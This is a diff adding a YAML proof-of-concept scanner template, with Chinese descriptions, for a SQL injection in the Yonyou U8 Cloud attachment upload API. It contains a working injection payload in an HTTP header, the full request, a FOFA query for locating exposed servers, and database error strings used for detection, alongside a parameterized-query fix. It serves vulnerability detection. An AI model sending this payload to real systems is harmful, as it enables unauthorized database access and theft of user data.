@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-0742-2'
+Name: 'Y3-33用友-U8-Cloud-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/u8cloud/api/hr/attachment/upload?mssql_error'
+    Headers: |-
+      system: -1' or 1=@@version--+
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Y3-33用友-U8-Cloud-SQL
+
+  漏洞描述：
+
+  用友U8
+  Cloud attachment/upload 接口处存在SQL注入漏洞，未授权的攻击者可通过此漏洞获取数据库权限，从而盗取用户数据，造成用户信息泄露。
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  body="/u8sl/Login.aspx" || body="/api/uclient/public/"
+
+  漏洞复现:
+
+  payload：
+
+  GET /u8cloud/api/hr/attachment/upload?mssql_error HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Linux; Android 11; motorola edge 20 fusion) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.61 Mobile Safari/537.36
+  Accept-Charset: utf-8
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  system: -1' or 1=@@version--+
+
+  效果图:
+  查询数据库版本
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-17695）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
